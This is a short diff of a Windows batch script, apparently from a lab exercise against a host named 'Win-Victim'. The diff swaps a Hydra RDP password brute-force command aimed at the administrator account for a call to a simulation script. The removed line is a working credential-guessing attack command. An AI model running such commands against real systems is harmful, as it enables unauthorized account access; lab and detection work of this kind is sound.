@@ -18,10 +18,8 @@ if "%VICTIM_IP%"=="" (
 echo Target: Win-Victim (!VICTIM_IP!)
 echo Protocol: RDP (Port 3389)
 echo.
-echo Launching rapid authentication attempts against victim...
-echo.
 
-wsl -e hydra -l administrator -P /home/asus/attack/passwords.txt -t 1 -W 1 -V rdp://!VICTIM_IP!
+python "%~dp0simulate_attack.py" !VICTIM_IP!
 
 echo.
 echo ========================================================
